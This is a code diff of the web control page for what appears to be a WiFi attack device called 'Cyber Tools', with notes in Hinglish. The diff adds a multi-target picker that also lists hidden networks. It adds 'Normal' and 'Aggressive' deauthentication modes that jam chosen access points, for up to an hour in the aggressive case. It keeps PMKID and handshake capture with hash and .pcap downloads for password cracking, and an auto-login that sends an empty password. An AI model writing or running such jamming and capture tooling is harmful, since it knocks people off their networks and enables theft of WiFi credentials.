@@ -20,6 +20,11 @@ pre{background:#0d1117;border:1px solid #30363d;border-radius:6px;padding:10px;f
 .login{max-width:340px;margin:60px auto}
 .badge{display:inline-block;padding:2px 8px;border-radius:10px;font-size:11px;background:#30363d}
 .badge.on{background:#238636}.badge.off{background:#30363d}
+.tgt-row{display:flex;align-items:center;gap:8px;padding:6px;border-bottom:1px solid #30363d;font-size:12px}
+.tgt-row input[type=checkbox]{flex:0 0 auto;min-width:0;width:16px;height:16px}
+.tgt-row .ssid{font-weight:bold;min-width:110px;overflow:hidden;text-overflow:ellipsis;white-space:nowrap}
+.tgt-row .hidden{color:#d29922}
+.tgt-row .bssid{color:#8b949e;font-family:monospace;font-size:11px}
 </style></head><body>
 <div class="top"><h1>&#128272; Cyber Tools</h1><a href="/admin">&larr; Admin</a></div>
 
@@ -31,45 +36,53 @@ pre{background:#0d1117;border:1px solid #30363d;border-radius:6px;padding:10px;f
 </div>
 
 <div id="toolView" class="wrap" style="display:none">
+
 <div class="card">
   <h2>Target Scan</h2>
   <div class="row"><button id="bScan" onclick="doScan()">Scan Networks</button><button class="g" onclick="clearScan()">Clear</button></div>
-  <pre id="scanOut">Ready.</pre>
+  <div id="targets" style="max-height:300px;overflow:auto;font-size:12px">Ready.</div>
+  <div class="note">Select up to 4 targets. Hidden SSID dikhega [Hidden] label ke saath, BSSID ke zariye select karein.</div>
 </div>
+
 <div class="card">
-  <h2>Deauth Monitor <span id="deauthBadge" class="badge off">idle</span></h2>
-  <div class="row"><button onclick="doDeauthMon()" class="g">Refresh</button><button class="g" onclick="clearLog()">Clear</button></div>
-  <pre id="deauthOut">Click Refresh.</pre>
+  <h2>Normal Deauth <span id="normBadge" class="badge off">idle</span></h2>
+  <div class="row"><button class="r" onclick="startNormal()">Start Normal</button><button class="g" onclick="stopAttack()">Stop</button></div>
+  <div class="note">1 min continuous jam, phir random 30/45/60s intervals par 8s burst (jab tak Stop).</div>
 </div>
+
+<div class="card">
+  <h2>Aggressive Deauth <span id="aggrBadge" class="badge off">idle</span></h2>
+  <div class="row"><input id="aggrMin" type="number" value="5" min="1" max="60" style="flex:0 0 90px"><span>min</span><button class="r" onclick="startAggr()">Start Aggressive</button><button class="g" onclick="stopAttack()">Stop</button></div>
+  <div class="note">Continuous deauth for set minutes. Poore time target AP jam rahega.</div>
+</div>
+
+<div class="card">
+  <h2>Status <span id="atkBadge" class="badge off">idle</span></h2>
+  <pre id="atkOut">Idle.</pre>
+</div>
+
 <div class="card">
   <h2>PMKID / Handshake Capture <span id="capBadge" class="badge off">idle</span></h2>
-  <div class="row"><button id="bCapStart" onclick="doCapStart()">Start Capture</button><button class="g" onclick="doCapStop()">Stop</button><button class="g" onclick="doCapReset()">Reset</button></div>
-  <div class="row"><button class="g" onclick="doPmkDownload()">Download PMKID (hashcat 22000)</button><button class="g" onclick="doPcapDownload()">Download .pcap</button></div>
+  <div class="row"><button id="bCapStart" onclick="doCapStart()">Start Capture</button><button class="g" onclick="doCapStop()">Stop</button></div>
+  <div class="row"><button class="g" onclick="doPmkDownload()">Download PMKID</button><button class="g" onclick="doPcapDownload()">Download .pcap</button></div>
   <pre id="capOut">Idle.</pre>
-  <div class="note">Passive sniff only — current channel par. Channel change nahi hota.</div>
+  <div class="note">Passive sniff only, current channel par.</div>
 </div>
+
 <div class="card">
-  <h2>Deauth Attack</h2>
-  <div class="row"><input id="dBssid" placeholder="BSSID (aa:bb:cc:dd:ee:ff)"><input id="dClient" placeholder="Client (khali = broadcast)" style="flex:0 0 160px"></div>
-  <div class="row"><button class="r" id="bDeauth" onclick="doDeauthStart()">Start Deauth</button><button class="g" onclick="doDeauthStop()">Stop</button><button class="g" onclick="doDeauthStatus()">Status</button></div>
-  <pre id="deauthAtkOut">Idle.</pre>
-  <div class="note">Active injection — repeater ki WiFi temporarily disturb ho sakti hai (expected).</div>
+  <h2>Deauth Monitor</h2>
+  <div class="row"><button onclick="doDeauthMon()" class="g">Refresh</button><button class="g" onclick="clearMon()">Clear</button></div>
+  <pre id="deauthOut">Click Refresh.</pre>
 </div>
+
 <div class="card">
   <h2>Evil Twin</h2>
-  <div class="row"><input placeholder="Target SSID" disabled><button class="r" disabled>Start Evil Twin (disabled)</button></div>
-  <div class="note warn">Same wajah — rogue beacon/AP injection repeater ko tor sakta hai. Disabled.</div>
+  <div class="note warn">Evil Twin / Beacon Spam / BLE abhi disabled (alag build mein add karenge).</div>
 </div>
+
 </div>
 <script>
-/* auto-login */
 function $(id){return document.getElementById(id)}
-(async function(){
-  try{
-    var r=await fetch('/api/cyber/auth',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({password:''})});
-    if(r.ok){var lv=$('loginView'),tv=$('toolView');if(lv)lv.style.display='none';if(tv)tv.style.display='block';}
-  }catch(e){}
-})();
 async function doLogin(){
   var p=$('pw').value;
   if(!p){$('loginMsg').textContent='Password likhein';return}
@@ -80,98 +93,113 @@ async function doLogin(){
   }catch(e){$('loginMsg').textContent='Error: '+e}
 }
 $('pw').addEventListener('keydown',function(e){if(e.key==='Enter')doLogin()});
-function slog(s,cls,el){var o=$(el||'scanOut');var d=document.createElement('div');if(cls)d.className=cls;d.textContent=s;o.appendChild(d);o.scrollTop=o.scrollHeight}
-function clearScan(){$('scanOut').textContent=''}
-function clearLog(){$('deauthOut').textContent=''}
-async function api(path,opt){try{var r=await fetch(path,opt);var t=await r.text();return {ok:r.ok,status:r.status,text:t}}catch(e){return {ok:false,status:0,text:String(e)}}}
+
+(async function(){
+  try{
+    var r=await fetch('/api/cyber/auth',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({password:''})});
+    if(r.ok){var lv=$('loginView'),tv=$('toolView');if(lv)lv.style.display='none';if(tv)tv.style.display='block';}
+  }catch(e){}
+})();
+
+var scanNets=[];
+function clearScan(){$('targets').innerHTML='Cleared.';scanNets=[]}
 async function doScan(){
-  $('bScan').disabled=true;$('scanOut').textContent='Scanning...\n';
-  var r=await api('/api/cyber/scan/start',{method:'POST',headers:{'Content-Type':'application/json'},body:'{}'});
-  if(!r.ok){slog('scan start fail: '+r.text,'err');$('bScan').disabled=false;return}
+  $('bScan').disabled=true;$('targets').innerHTML='Scanning...';
+  var r=await fetch('/api/cyber/scan/start',{method:'POST',headers:{'Content-Type':'application/json'},body:'{}'});
+  if(!r.ok){$('targets').innerHTML='scan start fail: '+await r.text();$('bScan').disabled=false;return}
   var tries=0;
   var iv=setInterval(async function(){
-    tries++;var g=await api('/api/cyber/scan');
-    try{var j=JSON.parse(g.text);
-      if(j.state==='done'){
-        clearInterval(iv);$('bScan').disabled=false;$('scanOut').textContent='';
-        slog('Found '+(j.nets?j.nets.length:0)+' networks (ch '+j.cur_ch+'):','ok');
-        (j.nets||[]).forEach(function(n){slog('  '+n.ssid+'  '+n.bssid+'  ch'+n.ch+'  '+n.rssi+'dBm  '+n.auth)});
-      } else if(j.state==='error'){clearInterval(iv);$('bScan').disabled=false;slog('Scan error: '+j.error,'err')}
-    }catch(e){}
-    if(tries>30){clearInterval(iv);$('bScan').disabled=false;slog('scan timeout','err')}
+    tries++;
+    var g=await fetch('/api/cyber/scan');
+    var j=await g.json();
+    if(j.state==='done'){
+      clearInterval(iv);$('bScan').disabled=false;
+      scanNets=j.nets||[];
+      var h='';
+      scanNets.forEach(function(n,i){
+        var hid=(!n.ssid||!n.ssid.length);
+        var ss=hid?'[Hidden]':n.ssid;
+        h+='<div class="tgt-row"><input type="checkbox" data-i="'+i+'"><span class="ssid'+(hid?' hidden':'')+'">'+ss+'</span><span class="bssid">'+n.bssid+'</span><span class="bssid">ch'+n.ch+'</span><span class="bssid">'+n.rssi+'dBm</span><span class="bssid">'+n.auth+'</span></div>';
+      });
+      $('targets').innerHTML=h||'(no networks)';
+    } else if(j.state==='error'){
+      clearInterval(iv);$('bScan').disabled=false;$('targets').innerHTML='Scan error: '+(j.error||'unknown');
+    }
+    if(tries>30){clearInterval(iv);$('bScan').disabled=false;$('targets').innerHTML='Scan timeout';}
   },1000);
 }
+function getSelected(){
+  var arr=[];
+  document.querySelectorAll('#targets input[type=checkbox]:checked').forEach(function(cb){
+    var i=parseInt(cb.dataset.i);
+    if(scanNets[i])arr.push({bssid:scanNets[i].bssid,client:''});
+  });
+  return arr.slice(0,4);
+}
+async function startNormal(){
+  var t=getSelected();
+  if(!t.length){alert('Pehle target(s) select karein (scan se)');return}
+  var r=await fetch('/api/cyber/deauth/start',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({targets:t,mode:'normal'})});
+  if(r.ok){$('atkOut').textContent='Normal deauth started for '+t.length+' targets.';pollAtk();}
+  else $('atkOut').textContent='fail: '+await r.text();
+}
+async function startAggr(){
+  var t=getSelected();
+  if(!t.length){alert('Pehle target(s) select karein');return}
+  var m=parseInt($('aggrMin').value)||5;
+  if(m<1)m=1; if(m>60)m=60;
+  var r=await fetch('/api/cyber/deauth/start',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({targets:t,mode:'aggressive',duration:m*60})});
+  if(r.ok){$('atkOut').textContent='Aggressive deauth started for '+t.length+' targets, '+m+' min.';pollAtk();}
+  else $('atkOut').textContent='fail: '+await r.text();
+}
+async function stopAttack(){
+  await fetch('/api/cyber/deauth/stop',{method:'POST',headers:{'Content-Type':'application/json'},body:'{}'});
+  $('atkOut').textContent='Stopped.';
+}
+var atkIv=null;
+function pollAtk(){
+  if(atkIv)clearInterval(atkIv);
+  atkIv=setInterval(async function(){
+    var r=await fetch('/api/cyber/deauth/status');if(!r.ok)return;
+    var j=await r.json();
+    $('atkOut').textContent='running: '+j.running+'  active: '+j.active_targets+'  sent: '+j.sent+'  err: '+j.err;
+    var b=$('atkBadge');
+    b.className='badge '+(j.running?'on':'off');
+    b.textContent=j.running?'active':'idle';
+    if(!j.running){clearInterval(atkIv);$('atkOut').textContent+='\nDONE';}
+  },1000);
+}
+function clearMon(){$('deauthOut').textContent=''}
 async function doDeauthMon(){
-  $('deauthOut').textContent='Loading...\n';
-  var r=await api('/api/cyber/deauth');
-  if(!r.ok){slog('fail: '+r.text,'err','deauthOut');return}
-  try{
-    var j=JSON.parse(r.text);
-    $('deauthOut').textContent='';
-    var b=$('deauthBadge');
-    b.className='badge '+(j.level==='ok'?'off':'on');
-    b.textContent=j.level||'idle';
-    slog('Level: '+j.level+'  (last 10s: '+j.c10+', broadcast: '+j.b10+', ours: '+j.o10+')','info','deauthOut');
-    (j.events||[]).forEach(function(e){slog('  '+e.age+'s  '+e.type+'  '+e.src+' -> '+e.dst+'  rssi '+e.rssi+(e.ours?'  [OURS]':''),'','deauthOut')});
-    if(!j.events||!j.events.length)slog('  (no events)','warn','deauthOut');
-  }catch(e){slog('parse: '+e,'err','deauthOut')}
+  var r=await fetch('/api/cyber/deauth');if(!r.ok)return;
+  var j=await r.json();
+  var o='Level: '+j.level+'  (last 10s: '+j.c10+', bcast: '+j.b10+', ours: '+j.o10+')\n';
+  (j.events||[]).forEach(function(e){
+    o+='  '+e.age+'s  '+e.type+'  '+e.src+' -> '+e.dst+'  rssi '+e.rssi+(e.ours?'  [OURS]':'')+'\n';
+  });
+  if(!j.events||!j.events.length)o+='  (no events)\n';
+  $('deauthOut').textContent=o;
 }
 async function doCapStart(){
-  var r=await api('/api/cyber/capture',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({action:'start'})});
-  if(r.ok){slog('Capture started.','ok','capOut');pollCap()}else slog('fail: '+r.text,'err','capOut');
+  var r=await fetch('/api/cyber/capture',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({action:'start'})});
+  if(r.ok){$('capOut').textContent='Capture started.';pollCap();}else $('capOut').textContent='fail';
 }
 async function doCapStop(){
-  await api('/api/cyber/capture',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({action:'stop'})});
-  slog('Stopped.','warn','capOut');
-}
-async function doCapReset(){
-  await api('/api/cyber/capture',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({action:'reset'})});
-  $('capOut').textContent='Reset.\n';
+  await fetch('/api/cyber/capture',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({action:'stop'})});
+  $('capOut').textContent='Stopped.';
 }
 var capIv=null;
 function pollCap(){
   if(capIv)clearInterval(capIv);
   capIv=setInterval(async function(){
-    var r=await api('/api/cyber/capture');
-    if(!r.ok)return;
-    try{
-      var j=JSON.parse(r.text);
-      var b=$('capBadge');
-      b.className='badge '+(j.state==='capturing'?'on':'off');
-      b.textContent=j.state;
-      $('capOut').textContent='State: '+j.state+'  ch'+j.channel+'\nFrames: '+j.total+'  ring: '+j.frames+'\nM1: '+j.m1+'  M2: '+j.m2+'  M3: '+j.m3+'  M4: '+j.m4+'  PMKID: '+j.pmkid+'\n';
-      if(j.pmkid>0)slog('PMKID mil gaya! Download PMKID par click karein.','ok','capOut');
-      if(j.m1>=1 && j.m2>=1)slog('Handshake hissa mila (M1+M2). Download .pcap karein.','ok','capOut');
-    }catch(e){}
+    var r=await fetch('/api/cyber/capture');if(!r.ok)return;
+    var j=await r.json();
+    $('capOut').textContent='State: '+j.state+'  ch'+j.channel+'\nFrames: '+j.total+'  ring: '+j.frames+'\nM1: '+j.m1+'  M2: '+j.m2+'  M3: '+j.m3+'  M4: '+j.m4+'  PMKID: '+j.pmkid;
+    var b=$('capBadge');
+    b.className='badge '+(j.state==='capturing'?'on':'off');
+    b.textContent=j.state;
   },2000);
 }
 async function doPmkDownload(){window.location='/api/cyber/pmkid'}
 async function doPcapDownload(){window.location='/api/cyber/pcap'}
-async function doDeauthStart(){
-  var b=$('dBssid').value.trim(), c=$('dClient').value.trim();
-  if(!b){$('deauthAtkOut').textContent='BSSID likhein';return}
-  var r=await api('/api/cyber/deauth/start',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({bssid:b,client:c||undefined})});
-  if(r.ok){slog('Deauth started.','ok','deauthAtkOut');pollDeauth()}else slog('fail: '+r.text,'err','deauthAtkOut');
-}
-async function doDeauthStop(){
-  await api('/api/cyber/deauth/stop',{method:'POST',headers:{'Content-Type':'application/json'},body:'{}'});
-  slog('Stopped.','warn','deauthAtkOut');
-}
-async function doDeauthStatus(){
-  var r=await api('/api/cyber/deauth/status');
-  if(!r.ok)return;
-  try{var j=JSON.parse(r.text);$('deauthAtkOut').textContent='running: '+j.running+'  sent: '+j.sent+'  err: '+j.err;}catch(e){}
-}
-var deauthIv=null;
-function pollDeauth(){
-  if(deauthIv)clearInterval(deauthIv);
-  deauthIv=setInterval(async function(){
-    var r=await api('/api/cyber/deauth/status');
-    if(!r.ok)return;
-    try{var j=JSON.parse(r.text);
-      $('deauthAtkOut').textContent='running: '+j.running+'  sent: '+j.sent+'  err: '+j.err;
-      if(!j.running){clearInterval(deauthIv);slog('Deauth finished.','ok','deauthAtkOut')}
-    }catch(e){}
-  },1000);
-}
 </script></body></html>
